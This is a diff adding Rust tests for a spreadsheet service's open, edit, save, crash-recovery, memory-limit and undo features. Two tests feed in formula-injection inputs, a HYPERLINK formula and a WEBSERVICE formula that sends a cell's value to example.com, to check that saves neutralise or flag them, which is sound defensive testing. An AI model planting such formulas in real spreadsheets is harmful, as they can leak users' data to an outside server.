@@ -1,0 +1,402 @@
+//! Sheets service tests with invented files.
+
+use std::fs;
+
+use kh_formats::{WriteBook, WriteCell, WriteFormat, WriteSheet, write_xlsx};
+use kh_sheets::{Axis, Block, BlockCell, BlockValue, NumberFormat, Range};
+use kh_store::names::WORK_DIR;
+use kh_store::{FileId, ProjectId};
+use serde::Serialize;
+
+use super::*;
+use crate::projects::tests::shell_with_project;
+
+pub(super) fn sample_xlsx() -> Vec<u8> {
+    let prices = WriteSheet {
+        name: "Prices".to_owned(),
+        rows: vec![
+            vec![WriteCell::text("item"), WriteCell::text("price")],
+            vec![
+                WriteCell::text("Beans"),
+                WriteCell::number(1000.0).with_format(WriteFormat::ugx()),
+            ],
+            vec![WriteCell::text("Maize"), WriteCell::number(500.0)],
+            vec![
+                WriteCell::text("Total"),
+                WriteCell::formula("SUM(B2:B3)").with_format(WriteFormat::ugx()),
+            ],
+        ],
+        widths: vec![Some(20.0)],
+        freeze_header: true,
+    };
+    let notes = WriteSheet {
+        name: "Notes".to_owned(),
+        rows: vec![vec![
+            WriteCell::text("=not a formula"),
+            WriteCell::formula("Prices!B4*2"),
+        ]],
+        widths: Vec::new(),
+        freeze_header: false,
+    };
+    let book = WriteBook {
+        sheets: vec![prices, notes],
+        charts: Vec::new(),
+    };
+    write_xlsx(&book).expect("xlsx")
+}
+
+fn id_of(shell: &Shell, project: &ProjectId, name: &str) -> FileId {
+    let rows = sheets_files(shell, project).expect("files");
+    rows.iter()
+        .find(|f| f.name == name)
+        .expect("listed")
+        .id
+        .clone()
+}
+
+fn json_of(value: &impl Serialize) -> String {
+    serde_json::to_string(value).expect("json")
+}
+
+/// Every cell of every sheet as (sheet, row, col, shown text, formula).
+fn dump(shell: &Shell, session: &str) -> Vec<(usize, usize, usize, String, Option<String>)> {
+    let state = sheets_state(shell, session).expect("state");
+    let mut out = Vec::new();
+    for sheet in 0..state.sheets.len() {
+        let view = sheets_window(shell, session, sheet, 0, 0, 50, 10).expect("window");
+        for (r, row) in view.rows.iter().enumerate() {
+            for (c, cell) in row.iter().enumerate() {
+                if !cell.text.is_empty() || cell.formula.is_some() {
+                    out.push((sheet, r, c, cell.text.clone(), cell.formula.clone()));
+                }
+            }
+        }
+    }
+    out
+}
+
+fn text_block(text: &str) -> Block {
+    Block {
+        origin: None,
+        rows: vec![vec![BlockCell {
+            value: BlockValue::Text(text.to_owned()),
+            format: None,
+        }]],
+    }
+}
+
+#[test]
+fn an_excel_file_opens_is_edited_saved_and_reopens_the_same() {
+    let (data, folder, shell, view) = shell_with_project();
+    let original = sample_xlsx();
+    fs::write(folder.path().join("book.xlsx"), &original).expect("book");
+    let id = id_of(&shell, &view.id, "book.xlsx");
+    let session = sheets_open(&shell, &view.id, &id).expect("open");
+    let sid = session.session_id.clone();
+    assert_eq!(session.format, Format::Xlsx);
+    assert_eq!(session.state.sheets.len(), 2);
+    assert_eq!(session.state.sheets[0].name, "Prices");
+    let before = sheets_window(&shell, &sid, 0, 0, 0, 5, 3).expect("window");
+    assert_eq!(before.rows[3][1].text, "1500");
+    assert_eq!(before.rows[3][1].formula.as_deref(), Some("=SUM(B2:B3)"));
+    let notes = sheets_window(&shell, &sid, 1, 0, 0, 1, 2).expect("notes");
+    assert_eq!(notes.rows[0][0].text, "=not a formula");
+    assert_eq!(notes.rows[0][0].formula, None);
+    assert_eq!(notes.rows[0][1].text, "3000");
+
+    sheets_set_cell(&shell, &sid, 0, 1, 1, "2000").expect("edit");
+    sheets_insert(&shell, &sid, 0, Axis::Row, 0, 1).expect("insert");
+    sheets_add_sheet(&shell, &sid, "Extra").expect("add");
+    sheets_set_cell(&shell, &sid, 2, 0, 0, "=Prices!B5+1").expect("cross");
+    sheets_set_frozen(&shell, &sid, 0, 1).expect("freeze");
+    sheets_set_width(&shell, &sid, 0, 0, 30.0).expect("width");
+    sheets_set_format(
+        &shell,
+        &sid,
+        0,
+        Range::cell(1, 4),
+        NumberFormat::Currency {
+            code: "UGX".to_owned(),
+            decimals: 0,
+        },
+    )
+    .expect("format");
+    let live = dump(&shell, &sid);
+    assert!(live.iter().any(|c| c.3 == "UGX 2,500"), "{live:?}");
+
+    let saved = sheets_save_xlsx(&shell, &sid).expect("save");
+    assert_eq!(saved.file.name, "book (edited).xlsx");
+    assert_eq!(saved.formulas_kept_as_text, 0);
+    assert!(!saved.state.dirty);
+    assert_eq!(
+        fs::read(folder.path().join("book.xlsx")).expect("read"),
+        original
+    );
+
+    let reopened_id = id_of(&shell, &view.id, "book (edited).xlsx");
+    let again = sheets_open(&shell, &view.id, &reopened_id).expect("reopen");
+    let mut live_plain = live.clone();
+    let mut again_plain = dump(&shell, &again.session_id);
+    live_plain.sort();
+    again_plain.sort();
+    // The saved file shows currency as a number format the reader does not read back, so the
+    // text of that one cell differs; every value and formula is compared.
+    let strip = |v: Vec<(usize, usize, usize, String, Option<String>)>| -> Vec<_> {
+        v.into_iter()
+            .map(|(s, r, c, t, f)| (s, r, c, t.replace("UGX ", "").replace(',', ""), f))
+            .collect()
+    };
+    assert_eq!(strip(live_plain), strip(again_plain));
+    let widths = sheets_window(&shell, &again.session_id, 0, 0, 0, 1, 1).expect("w");
+    assert_eq!(widths.frozen_rows, 0, "frozen rows are not read back yet");
+    for text in [json_of(&session), json_of(&saved), json_of(&before)] {
+        assert!(!text.contains(&*folder.path().to_string_lossy()), "{text}");
+        assert!(!text.contains(&*data.path().to_string_lossy()), "{text}");
+    }
+}
+
+#[test]
+fn saving_never_overwrites_and_csv_is_named_for_its_sheet() {
+    let (_d, folder, shell, view) = shell_with_project();
+    fs::write(folder.path().join("book.xlsx"), sample_xlsx()).expect("book");
+    let id = id_of(&shell, &view.id, "book.xlsx");
+    let sid = sheets_open(&shell, &view.id, &id).expect("open").session_id;
+    let first = sheets_save_xlsx(&shell, &sid).expect("one");
+    let second = sheets_save_xlsx(&shell, &sid).expect("two");
+    assert_eq!(first.file.name, "book (edited).xlsx");
+    assert_eq!(second.file.name, "book (edited 2).xlsx");
+    let csv = sheets_save_csv(&shell, &sid, 1).expect("csv");
+    assert_eq!(csv.file.name, "book - Notes (edited).csv");
+    assert!(csv.not_kept.iter().any(|n| n.contains("Other sheets")));
+    let text = fs::read_to_string(folder.path().join("book - Notes (edited).csv")).expect("csv");
+    assert!(text.starts_with("'=not a formula,3000"), "{text}");
+}
+
+#[test]
+fn csv_saves_neutralise_formula_starts_and_quote_commas() {
+    let (_d, folder, shell, view) = shell_with_project();
+    fs::write(folder.path().join("a.csv"), "name,score\nAda,5\n").expect("csv");
+    let id = id_of(&shell, &view.id, "a.csv");
+    let sid = sheets_open(&shell, &view.id, &id).expect("open").session_id;
+    sheets_paste(
+        &shell,
+        &sid,
+        0,
+        0,
+        2,
+        text_block("=HYPERLINK(\"http://example.com\")"),
+    )
+    .expect("p");
+    sheets_set_cell(&shell, &sid, 0, 1, 2, "a, \"b\"").expect("q");
+    sheets_set_cell(&shell, &sid, 0, 1, 1, "-5").expect("neg");
+    let saved = sheets_save_csv(&shell, &sid, 0).expect("save");
+    assert_eq!(saved.file.name, "a (edited).csv");
+    let text = fs::read_to_string(folder.path().join("a (edited).csv")).expect("read");
+    assert_eq!(
+        text,
+        "name,score\r\nAda,-5\r\n\"'=HYPERLINK(\"\"http://example.com\"\")\",\"a, \"\"b\"\"\"\r\n"
+    );
+    assert_eq!(
+        fs::read_to_string(folder.path().join("a.csv")).expect("orig"),
+        "name,score\nAda,5\n"
+    );
+}
+
+#[test]
+fn a_formula_that_reaches_outside_is_counted_and_written_as_text() {
+    let (_d, folder, shell, view) = shell_with_project();
+    fs::write(folder.path().join("a.csv"), "x\n1\n").expect("csv");
+    let id = id_of(&shell, &view.id, "a.csv");
+    let sid = sheets_open(&shell, &view.id, &id).expect("open").session_id;
+    sheets_set_cell(
+        &shell,
+        &sid,
+        0,
+        1,
+        1,
+        "=WEBSERVICE(\"http://example.com/\"&A2)",
+    )
+    .expect("f");
+    let saved = sheets_save_xlsx(&shell, &sid).expect("save");
+    assert_eq!(saved.formulas_kept_as_text, 1);
+    assert!(saved.not_kept.iter().any(|n| n.contains("outside")));
+}
+
+#[test]
+fn edits_survive_a_crash_and_a_torn_last_line_is_cut_off() {
+    let (data, folder, shell, view) = shell_with_project();
+    fs::write(folder.path().join("a.csv"), "x,y\n1,2\n").expect("csv");
+    let id = id_of(&shell, &view.id, "a.csv");
+    let sid = sheets_open(&shell, &view.id, &id).expect("open").session_id;
+    assert!(
+        sheets_files(&shell, &view.id)
+            .expect("files")
+            .iter()
+            .all(|f| f.has_recovery)
+    );
+    sheets_set_cell(&shell, &sid, 0, 0, 1, "10").expect("a");
+    sheets_set_cell(&shell, &sid, 0, 2, 1, "=A2+B2").expect("b");
+    sheets_add_sheet(&shell, &sid, "More").expect("sheet");
+    sheets_undo(&shell, &sid).expect("undo");
+    let journal = folder
+        .path()
+        .join(WORK_DIR)
+        .join("sheets-journal")
+        .join(format!("{}.jsonl", id.as_str()));
+    let mut text = fs::read_to_string(&journal).expect("journal");
+    text.push_str("{\"op\":\"setCell\",\"sheet\":0,");
+    fs::write(&journal, text).expect("tear");
+    // A crash: the first shell is gone without closing or saving.
+    std::mem::forget(shell);
+    let shell2 = Shell::new(data.path().to_path_buf()).expect("shell");
+    let view2 = projects::project_open(&shell2, &view.id).expect("project");
+    let again = sheets_open(&shell2, &view2.id, &id).expect("recover");
+    assert_eq!(again.recovered_edits, 4);
+    assert!(again.state.dirty);
+    assert_eq!(again.state.sheets.len(), 1);
+    let w = sheets_window(&shell2, &again.session_id, 0, 0, 0, 2, 3).expect("w");
+    assert_eq!(w.rows[1][2].text, "12");
+    sheets_set_cell(&shell2, &again.session_id, 0, 1, 1, "7").expect("more");
+    // The journal still reads cleanly after adding to a cut-off one.
+    let third = sheets_state(&shell2, &again.session_id).expect("state");
+    assert!(third.recovery_on);
+    sheets_close(&shell2, &again.session_id).expect("close");
+    let last = sheets_open(&shell2, &view2.id, &id).expect("again");
+    assert_eq!(last.recovered_edits, 5);
+    let w = sheets_window(&shell2, &last.session_id, 0, 0, 0, 2, 3).expect("w");
+    assert_eq!(w.rows[1][2].text, "17");
+    let fresh = sheets_discard_changes(&shell2, &last.session_id).expect("discard");
+    assert!(!fresh.dirty);
+    let w = sheets_window(&shell2, &last.session_id, 0, 0, 0, 2, 3).expect("w");
+    assert_eq!(w.rows[1][0].text, "1");
+}
+
+#[test]
+fn a_journal_for_an_older_file_is_not_replayed_and_a_saved_close_clears_it() {
+    let (_d, folder, shell, view) = shell_with_project();
+    let path = folder.path().join("a.csv");
+    fs::write(&path, "x\n1\n").expect("csv");
+    let id = id_of(&shell, &view.id, "a.csv");
+    let sid = sheets_open(&shell, &view.id, &id).expect("open").session_id;
+    sheets_set_cell(&shell, &sid, 0, 0, 1, "99").expect("edit");
+    sheets_close(&shell, &sid).expect("close");
+    fs::write(&path, "x\n1\n2\n3\n").expect("changed elsewhere");
+    let next = sheets_open(&shell, &view.id, &id).expect("open");
+    assert_eq!(next.recovered_edits, 0);
+    let w = sheets_window(&shell, &next.session_id, 0, 0, 0, 2, 1).expect("w");
+    assert_eq!(w.rows[1][0].text, "1");
+    sheets_save_csv(&shell, &next.session_id, 0).expect("save");
+    sheets_close(&shell, &next.session_id).expect("close");
+    assert!(!sheets_files(&shell, &view.id).expect("files")[0].has_recovery);
+}
+
+#[test]
+fn a_big_file_is_refused_in_plain_words_that_point_to_clean() {
+    let (_d, folder, shell, view) = shell_with_project();
+    let row = vec!["1"; 1001].join(",");
+    let mut text = String::new();
+    for _ in 0..1001 {
+        text.push_str(&row);
+        text.push('\n');
+    }
+    fs::write(folder.path().join("wide.csv"), text).expect("csv");
+    let id = id_of(&shell, &view.id, "wide.csv");
+    let error = sheets_open(&shell, &view.id, &id).expect_err("too big");
+    assert_eq!(error.code, "too-big-for-sheets");
+    assert!(error.message.contains("Clean"));
+    assert_eq!(shell.memory().used(), 0);
+    let by_size = files::check_size(files::MAX_CSV_BYTES + 1, Format::Csv).expect_err("size");
+    assert!(by_size.message.contains("Clean"));
+    assert!(files::check_size(files::MAX_XLSX_BYTES, Format::Xlsx).is_ok());
+}
+
+#[test]
+fn the_memory_budget_is_shared_and_a_change_that_does_not_fit_is_taken_back() {
+    let (_d, folder, shell, view) = shell_with_project();
+    fs::write(folder.path().join("a.csv"), "x\n1\n").expect("csv");
+    let id = id_of(&shell, &view.id, "a.csv");
+    shell.memory().set_budget(100);
+    assert_eq!(
+        sheets_open(&shell, &view.id, &id).expect_err("none").code,
+        "too-much-memory"
+    );
+    assert_eq!(shell.memory().used(), 0);
+
+    shell.memory().set_budget(CELL_BYTES * 4);
+    let sid = sheets_open(&shell, &view.id, &id).expect("open").session_id;
+    assert_eq!(shell.memory().used(), CELL_BYTES * 2);
+    let rows = vec![vec!["5".to_owned(); 3]; 3];
+    let error = sheets_paste_text(&shell, &sid, 0, 3, 0, rows).expect_err("too much");
+    assert_eq!(error.code, "too-much-memory");
+    let state = sheets_state(&shell, &sid).expect("state");
+    assert_eq!(state.filled_cells, 2);
+    assert!(!state.can_redo);
+    assert_eq!(shell.memory().used(), CELL_BYTES * 2);
+    sheets_close(&shell, &sid).expect("close");
+    assert_eq!(shell.memory().used(), 0);
+}
+
+#[test]
+fn only_two_workbooks_open_at_once_and_bad_sheet_names_are_refused() {
+    let (_d, folder, shell, view) = shell_with_project();
+    for name in ["a.csv", "b.csv", "c.csv"] {
+        fs::write(folder.path().join(name), "x\n1\n").expect("csv");
+    }
+    let open = |name: &str| sheets_open(&shell, &view.id, &id_of(&shell, &view.id, name));
+    let a = open("a.csv").expect("a");
+    open("b.csv").expect("b");
+    assert_eq!(open("c.csv").expect_err("third").code, "too-many-open");
+    for bad in ["", "a/b", "[x]", "'q", &"n".repeat(32)] {
+        let error = sheets_add_sheet(&shell, &a.session_id, bad).expect_err("bad name");
+        assert_eq!(error.code, "bad-sheet-name", "{bad}");
+    }
+    assert_eq!(
+        sheets_state(&shell, "w99").expect_err("unknown").code,
+        "not-found"
+    );
+}
+
+#[test]
+fn undo_and_redo_work_through_the_service_including_a_new_sheet() {
+    let (_d, folder, shell, view) = shell_with_project();
+    fs::write(folder.path().join("a.csv"), "x\n1\n").expect("csv");
+    let id = id_of(&shell, &view.id, "a.csv");
+    let sid = sheets_open(&shell, &view.id, &id).expect("open").session_id;
+    sheets_add_sheet(&shell, &sid, "Two").expect("add");
+    sheets_fill(
+        &shell,
+        &sid,
+        0,
+        Range {
+            col0: 0,
+            row0: 1,
+            col1: 0,
+            row1: 3,
+        },
+        FillDirection::Down,
+    )
+    .expect("fill");
+    sheets_clear(&shell, &sid, 0, Range::cell(0, 1)).expect("clear");
+    let copied = sheets_copy(
+        &shell,
+        &sid,
+        0,
+        Range {
+            col0: 0,
+            row0: 2,
+            col1: 0,
+            row1: 3,
+        },
+    )
+    .expect("copy");
+    sheets_paste(&shell, &sid, 0, 3, 0, copied).expect("paste");
+    sheets_delete(&shell, &sid, 0, Axis::Column, 3, 1).expect("delete");
+    for _ in 0..4 {
+        assert!(sheets_undo(&shell, &sid).expect("undo").can_undo);
+    }
+    let state = sheets_undo(&shell, &sid).expect("last");
+    assert_eq!(state.sheets.len(), 1);
+    assert!(!state.can_undo);
+    let state = sheets_redo(&shell, &sid).expect("redo");
+    assert_eq!(state.sheets.len(), 2);
+}
